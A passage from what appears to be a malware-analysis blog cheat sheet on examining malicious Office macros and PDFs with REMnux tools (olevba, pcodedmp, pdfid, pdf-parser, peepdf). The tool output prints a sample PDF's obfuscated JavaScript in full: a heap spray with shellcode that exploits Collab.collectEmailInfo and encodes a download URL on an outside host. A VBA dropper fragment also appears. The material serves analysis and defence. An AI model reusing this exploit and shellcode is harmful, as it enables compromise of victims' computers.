+-------------------------------------------------------------------------------
+PARSING VBA CODE:
+INFO parsed Sub Workbook_Open (): 3 statement(s)
+&lt;---snip---&gt;
+-------------------------------------------------------------------------------
+PARSING VBA CODE:
+INFO parsed Sub Mace5 (): 2 statement(s)
+INFO parsed Sub Maceo8 (): 2 statement(s)
+INFO parsed Sub unAldizip ([ByRef Fname as Variant, ByRef FileNameFolder as Variant]): 4 statement(s)
+-------------------------------------------------------------------------------
+VBA MACRO Module2.bas
+in file:  - OLE stream: u'_VBA_PROJECT_CUR/VBA/Module2'
+- - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - -
+-------------------------------------------------------------------------------
+VBA CODE (with long lines collapsed):
+Sub userAldiLoadr()
+
+Dim path_Aldi_file As String
+Dim file_Aldi_name  As String
+Dim zip_Aldi_file  As Variant
+Dim fldr_Aldi_name  As Variant
+
+Dim byt() As Byte
+
+Dim ar1Aldi() As String
+
+file_Aldi_name = "dhrwarhsav"
+
+fldr_Aldi_name = Environ$("ALLUSERSPROFILE") &amp; "\Edlacar\"
+</code></pre>
+
+<h2 id="vba-debugging">VBA Debugging</h2>
+
+<p>In Microsoft Office, press <code>Alt + F11</code> to view Macro code.</p>
+
+<p><img loading="lazy" src="https://github.com/fareedfauzi/fareedfauzi.github.io/assets/56353946/1ee1c03b-946d-47cf-944e-8cc1802a770e" alt="image"></p>
+
+<p>Breakpoint on the code, usually on entry point of the code -&gt; run the VBA -&gt; Watch local variable</p>
+
+<h1 id="vba-stomping-if-macro-was-destroyed">VBA stomping (if macro was destroyed)</h1>
+
+<p>Use pcodedmp to disassemble p-code macro code from filename.doc</p>
+
+<pre><code>remnux@remnux:~/Desktop$ pcodedmp macro-sample.xls -d
+Processing file: macro-sample.xls
+===============================================================================
+Module streams:
+_VBA_PROJECT_CUR/VBA/ThisWorkbook - 1275 bytes
+Line #0:
+FuncDefn (Private Sub Workbook_Open())
+Line #1:
+ArgsCall (Call) userAldiLoadr 0x0000
+Line #2:
+Ld xlSheetVisible
+Ld Sheet3
+&lt;---snip---&gt;
+Line #4:
+Ld xl3DAreaStacked
+MemStWith LineStyle
+Line #5:
+Line #6:
+EndWith
+Line #7:
+Line #8:
+StartWithExpr
+Ld xlEdgeRight
+Ld Selection
+ArgsMemLd Borders 0x0001
+&lt;---snip---&gt;
+Line #20:
+FuncDefn (Sub Maceo8())
+</code></pre>
+
+<h1 id="pdf-analysis">PDF Analysis</h1>
+
+<h2 id="interesting-pdf-keywords">Interesting PDF keywords</h2>
+
+<ol>
+<li>/OpenAction</li>
+<li>/AA</li>
+<li>/Javascript</li>
+<li>/JS</li>
+<li>/Names</li>
+<li>/EmbeddedFile</li>
+<li>/URI</li>
+<li>/SubmitForm</li>
+<li>/Launch</li>
+<li>/ASCIIHexDecode</li>
+<li>/LZWDecode</li>
+<li>/FlateDecode</li>
+<li>/ASCII85Decode</li>
+<li>/Crypt</li>
+</ol>
+
+<h2 id="pdfidpy">pdfid.py</h2>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ pdfid.py badpdf.pdf
+PDFiD 0.2.1 badpdf.pdf
+ PDF Header: %PDF-1.3
+ obj                   14
+ endobj                14
+ stream                 2
+ endstream              2
+ xref                   1
+ trailer                1
+ startxref              1
+ /Page                  1
+ /Encrypt               0
+ /ObjStm                0
+ /JS                    2
+ /JavaScript            3
+ /AA                    0
+ /OpenAction            1
+ /AcroForm              1
+ /JBIG2Decode           0
+ /RichMedia             0
+ /Launch                0
+ /EmbeddedFile          0
+ /XFA                   0
+ /Colors &gt; 2^24         0
+</code></pre>
+
+<h2 id="pdf-parserpy">pdf-parser.py</h2>
+
+<h3 id="search-for-interesting-keyword">Search for interesting keyword</h3>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ pdf-parser.py --search openaction badpdf.pdf
+This program has not been tested with this version of Python (3.8.10)
+Should you encounter problems, please use Python version 3.4.2
+obj 1 0
+ Type: /Catalog
+ Referencing: 2 0 R, 3 0 R, 4 0 R, 5 0 R, 6 0 R, 7 0 R
+
+  &lt;&lt;
+    /OpenAction
+      &lt;&lt;
+        /JS '(this.zfnvkWYOKv\\(\\))'
+        /S /JavaScript
+      &gt;&gt;
+    /Threads 2 0 R
+    /Outlines 3 0 R
+    /Pages 4 0 R
+    /ViewerPreferences
+      &lt;&lt;
+        /PageDirection /L2R
+      &gt;&gt;
+    /PageLayout /SinglePage
+    /AcroForm 5 0 R
+    /Dests 6 0 R
+    /Names 7 0 R
+    /Type /Catalog
+  &gt;&gt;
+</code></pre>
+
+<h3 id="parse-specific-object">Parse specific object</h3>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ pdf-parser.py --object 10 badpdf.pdf
+This program has not been tested with this version of Python (3.8.10)
+Should you encounter problems, please use Python version 3.4.2
+obj 10 0
+ Type:
+ Referencing: 12 0 R
+
+  &lt;&lt;
+    /Names [(New_Script) 12 0 R]
+  &gt;&gt;
+</code></pre>
+
+<h3 id="parse-object-with-output-raw-format">Parse object with output raw format</h3>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ pdf-parser.py --object 13 -f -w badpdf.pdf
+This program has not been tested with this version of Python (3.8.10)
+Should you encounter problems, please use Python version 3.4.2
+obj 13 0
+ Type:
+ Referencing:
+ Contains stream
+
+  &lt;&lt;
+    /Filter /FlateDecode
+    /Length 1183
+  &gt;&gt;
+
+ b'\r\n\r\nfunction zfnvkWYOKv()\r\n{\r\n\tgwKPaJSHReD0hTAD51qao1s = unescape("%u4343%u4343%u0feb%u335b%u66c9%u80b9%u8001%uef33%ue243%uebfa%ue805%uffec%uffff%u8b7f%udf4e%uefef%u64ef%ue3af%u9f64%u42f3%u9f64%u6ee7%uef03%uefeb%u64ef%ub903%u6187%ue1a1%u0703%uef11%uefef%uaa66%ub9eb%u7787%u6511%u07e1%uef1f%uefef%uaa66%ub9e7%uca87%u105f%u072d%uef0d%uefef%uaa66%ub9e3%u0087%u0f21%u078f%uef3b%uefef%uaa66%ub9ff%u2e87%u0a96%u0757%uef29%uefef%uaa66%uaffb%ud76f%u9a2c%u6615%uf7aa%ue806%uefee%ub1ef%u9a66%u64cb%uebaa%uee85%u64b6%uf7ba%u07b9%uef64%uefef%u87bf%uf5d9%u9fc0%u7807%uefef%u66ef%uf3aa%u2a64%u2f6c%u66bf%ucfaa%u1087%uefef%ubfef%uaa64%u85fb%ub6ed%uba64%u07f7%uef8e%uefef%uaaec%u28cf%ub3ef%uc191%u288a%uebaf%u8a97%uefef%u9a10%u64cf%ue3aa%uee85%u64b6%uf7ba%uaf07%uefef%u85ef%ub7e8%uaaec%udccb%ubc34%u10bc%ucf9a%ubcbf%uaa64%u85f3%ub6ea%uba64%u07f7%uefcc%uefef%uef85%u9a10%u64cf%ue7aa%ued85%u64b6%uf7ba%uff07%uefef%u85ef%u6410%uffaa%uee85%u64b6%uf7ba%uef07%uefef%uaeef%ubdb4%u0eec%u0eec%u0eec%u0eec%u036c%ub5eb%u64bc%u0d35%ubd18%u0f10%u64ba%u6403%ue792%ub264%ub9e3%u9c64%u64d3%uf19b%uec97%ub91c%u9964%ueccf%udc1c%ua626%u42ae%u2cec%udcb9%ue019%uff51%u1dd5%ue79b%u212e%uece2%uaf1d%u1e04%u11d4%u9ab1%ub50a%u0464%ub564%ueccb%u8932%ue364%u64a4%uf3b5%u32ec%ueb64%uec64%ub12a%u2db2%uefe7%u1b07%u1011%uba10%ua3bd%ua0a2%uefa1%u7468%u7074%u2F3A%u372F%u2E38%u3031%u2E39%u3033%u352E%u632F%u756F%u746E%u302F%u3530%u4441%u3635%u2F46%u6F6C%u6461%u702E%u7068%u703F%u6664%u613D%u3836%u6534%u6563%u6565%u3637%u6366%u3235%u3732%u3337%u3832%u6136%u3938%u6235%u3863%u3334%u0036");\r\n\r\n\ttuVglXABgYUAQFEYVPi3lf = unescape("%u9090%u9090"); nDsGdY1TdZUDCCpNeYRdk28BeZ5R = 20 + gwKPaJSHReD0hTAD51qao1s.length\r\n\twhile (tuVglXABgYUAQFEYVPi3lf.length &lt; nDsGdY1TdZUDCCpNeYRdk28BeZ5R) tuVglXABgYUAQFEYVPi3lf += tuVglXABgYUAQFEYVPi3lf;\r\n\tvmRV3x9BCtZs = tuVglXABgYUAQFEYVPi3lf.substring(0, nDsGdY1TdZUDCCpNeYRdk28BeZ5R);\r\n\tdVghsR4KOJoE6WzWkTW0vz = tuVglXABgYUAQFEYVPi3lf.substring(0, tuVglXABgYUAQFEYVPi3lf.length-nDsGdY1TdZUDCCpNeYRdk28BeZ5R);\r\n\twhile(dVghsR4KOJoE6WzWkTW0vz.length + nDsGdY1TdZUDCCpNeYRdk28BeZ5R &lt; 0x40000) dVghsR4KOJoE6WzWkTW0vz = dVghsR4KOJoE6WzWkTW0vz + dVghsR4KOJoE6WzWkTW0vz + vmRV3x9BCtZs;\r\n\r\n\tdddA9SvmIp7bFVTvbRcRoFQ = new Array();\r\n\r\n\tfor ( i = 0; i &lt; 2020; i++ ) dddA9SvmIp7bFVTvbRcRoFQ[i] = dVghsR4KOJoE6WzWkTW0vz + gwKPaJSHReD0hTAD51qao1s;\r\n\r\n\tfunction rHjX2qS2YpWWuvNjX9JfKZ3F(qlrSKFKRQUuUXlV0ES9I6oz4pM, oq7g9J0RSV3FcMgr9DLvvDY8ee)\r\n\t{\r\n\t\tvar lTZGviUaML2vE40mHbYk = "";\r\n\r\n\t\twhile (--qlrSKFKRQUuUXlV0ES9I6oz4pM &gt;= 0) lTZGviUaML2vE40mHbYk += oq7g9J0RSV3FcMgr9DLvvDY8ee;\r\n\t\treturn lTZGviUaML2vE40mHbYk;\r\n\t}\r\n\r\n\tCollab.collectEmailInfo({msg:rHjX2qS2YpWWuvNjX9JfKZ3F(4096, unescape("%u0909%u0909"))});\r\n}\r\n\r\n'
+
+remnux@siftworkstation: ~/Work
+$ pdf-parser.py --object 13 -f -w -d obj13.js badpdf.pdf
+This program has not been tested with this version of Python (3.8.10)
+Should you encounter problems, please use Python version 3.4.2
+obj 13 0
+ Type:
+ Referencing:
+ Contains stream
+
+  &lt;&lt;
+    /Filter /FlateDecode
+    /Length 1183
+  &gt;&gt;
+</code></pre>
+
+<h3 id="scan-with-yara-rule">Scan with yara rule</h3>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ pdf-parser.py -y yara.yar badpdf.pdf
+</code></pre>
+
+<h2 id="peepdf">peepdf</h2>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ peepdf -i badpdf.pdf
+Warning: PyV8 is not installed!!
+
+File: badpdf.pdf
+MD5: 2264dd0ee26d8e3fbdf715dd0d807569
+SHA1: 99a84407ad137c16c54310ccf360f89999676520
+SHA256: ad6cedb0d1244c1d740bf5f681850a275c4592281cdebb491ce533edd9d6a77d
+Size: 2754 bytes
+Version: 1.3
+Binary: True
+Linearized: False
+Encrypted: False
+Updates: 0
+Objects: 14
+Streams: 2
+URIs: 0
+Comments: 0
+Errors: 0
+
+Version 0:
+    Catalog: 1
+    Info: 14
+    Objects (14): [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14]
+    Streams (2): [11, 13]
+        Encoded (2): [11, 13]
+    Objects with JS code (2): [1, 13]
+    Suspicious elements:
+        /AcroForm (1): [1]
+        /OpenAction (1): [1]
+        /Names (2): [1, 10]
+        /JS (2): [1, 12]
+        /JavaScript (3): [1, 7, 12]
+        Collab.collectEmailInfo (CVE-2007-5659) (1): [13]
+
+
+
+PPDF&gt; object 13
+
+&lt;&lt; /Length 1183
+/Filter /FlateDecode &gt;&gt;
+stream
+
+
+function zfnvkWYOKv()
+{
+    gwKPaJSHReD0hTAD51qao1s = unescape("%u4343%u4343%u0feb%u335b%u66c9%u80b9%u8001%uef33%ue243%uebfa%ue805%uffec%uffff%u8b7f%udf4e%uefef%u64ef%ue3af%u9f64%u42f3%u9f64%u6ee7%uef03%uefeb%u64ef%ub903%u6187%ue1a1%u0703%uef11%uefef%uaa66%ub9eb%u7787%u6511%u07e1%uef1f%uefef%uaa66%ub9e7%uca87%u105f%u072d%uef0d%uefef%uaa66%ub9e3%u0087%u0f21%u078f%uef3b%uefef%uaa66%ub9ff%u2e87%u0a96%u0757%uef29%uefef%uaa66%uaffb%ud76f%u9a2c%u6615%uf7aa%ue806%uefee%ub1ef%u9a66%u64cb%uebaa%uee85%u64b6%uf7ba%u07b9%uef64%uefef%u87bf%uf5d9%u9fc0%u7807%uefef%u66ef%uf3aa%u2a64%u2f6c%u66bf%ucfaa%u1087%uefef%ubfef%uaa64%u85fb%ub6ed%uba64%u07f7%uef8e%uefef%uaaec%u28cf%ub3ef%uc191%u288a%uebaf%u8a97%uefef%u9a10%u64cf%ue3aa%uee85%u64b6%uf7ba%uaf07%uefef%u85ef%ub7e8%uaaec%udccb%ubc34%u10bc%ucf9a%ubcbf%uaa64%u85f3%ub6ea%uba64%u07f7%uefcc%uefef%uef85%u9a10%u64cf%ue7aa%ued85%u64b6%uf7ba%uff07%uefef%u85ef%u6410%uffaa%uee85%u64b6%uf7ba%uef07%uefef%uaeef%ubdb4%u0eec%u0eec%u0eec%u0eec%u036c%ub5eb%u64bc%u0d35%ubd18%u0f10%u64ba%u6403%ue792%ub264%ub9e3%u9c64%u64d3%uf19b%uec97%ub91c%u9964%ueccf%udc1c%ua626%u42ae%u2cec%udcb9%ue019%uff51%u1dd5%ue79b%u212e%uece2%uaf1d%u1e04%u11d4%u9ab1%ub50a%u0464%ub564%ueccb%u8932%ue364%u64a4%uf3b5%u32ec%ueb64%uec64%ub12a%u2db2%uefe7%u1b07%u1011%uba10%ua3bd%ua0a2%uefa1%u7468%u7074%u2F3A%u372F%u2E38%u3031%u2E39%u3033%u352E%u632F%u756F%u746E%u302F%u3530%u4441%u3635%u2F46%u6F6C%u6461%u702E%u7068%u703F%u6664%u613D%u3836%u6534%u6563%u6565%u3637%u6366%u3235%u3732%u3337%u3832%u6136%u3938%u6235%u3863%u3334%u0036");
+
+    tuVglXABgYUAQFEYVPi3lf = unescape("%u9090%u9090"); nDsGdY1TdZUDCCpNeYRdk28BeZ5R = 20 + gwKPaJSHReD0hTAD51qao1s.length
+    while (tuVglXABgYUAQFEYVPi3lf.length &lt; nDsGdY1TdZUDCCpNeYRdk28BeZ5R) tuVglXABgYUAQFEYVPi3lf += tuVglXABgYUAQFEYVPi3lf;
+    vmRV3x9BCtZs = tuVglXABgYUAQFEYVPi3lf.substring(0, nDsGdY1TdZUDCCpNeYRdk28BeZ5R);
+    dVghsR4KOJoE6WzWkTW0vz = tuVglXABgYUAQFEYVPi3lf.substring(0, tuVglXABgYUAQFEYVPi3lf.length-nDsGdY1TdZUDCCpNeYRdk28BeZ5R);
+    while(dVghsR4KOJoE6WzWkTW0vz.length + nDsGdY1TdZUDCCpNeYRdk28BeZ5R &lt; 0x40000) dVghsR4KOJoE6WzWkTW0vz = dVghsR4KOJoE6WzWkTW0vz + dVghsR4KOJoE6WzWkTW0vz + vmRV3x9BCtZs;
+
+    dddA9SvmIp7bFVTvbRcRoFQ = new Array();
+
+    for ( i = 0; i &lt; 2020; i++ ) dddA9SvmIp7bFVTvbRcRoFQ[i] = dVghsR4KOJoE6WzWkTW0vz + gwKPaJSHReD0hTAD51qao1s;
+
+    function rHjX2qS2YpWWuvNjX9JfKZ3F(qlrSKFKRQUuUXlV0ES9I6oz4pM, oq7g9J0RSV3FcMgr9DLvvDY8ee)
+    {
+        var lTZGviUaML2vE40mHbYk = "";
+
+        while (--qlrSKFKRQUuUXlV0ES9I6oz4pM &gt;= 0) lTZGviUaML2vE40mHbYk += oq7g9J0RSV3FcMgr9DLvvDY8ee;
+        return lTZGviUaML2vE40mHbYk;
+    }
+
+    Collab.collectEmailInfo({msg:rHjX2qS2YpWWuvNjX9JfKZ3F(4096, unescape("%u0909%u0909"))});
+}
+
+
+endstream
+
+PPDF&gt; object 13 &gt; jsdump.js # dump to file
+PPDF&gt;
+</code></pre>
+
+<h1 id="js-analysis-and-deobfuscation">JS Analysis and deobfuscation</h1>
+
+<p>Basic one:
+1. Beautify the code
+2. Remove variables that is only used once
+3. Replace complicated values with readble values
+4. Rename variables names
+5. Manual deobfuscation using above steps and add some codes to debug the JS, such as <code>document.write(interesting_var)</code> or add new line of code to call the interesting function <code>interesting_function()</code></p>
+
+<h1 id="zelsters-cheatsheet">Zelster's Cheatsheet</h1>
+
+<p><img loading="lazy" src="https://user-images.githubusercontent.com/56353946/227059639-92f25596-bfdf-48af-9f6f-ba5e1e5405ab.png" alt="image"></p>
+</div>
+    </article>
+  </main>
+  <footer class="site-footer wrap"><span>Fareed Fauzi</span><a href="#top">Back to top <span aria-hidden="true">↑</span></a></footer>
+</body>
+</html>
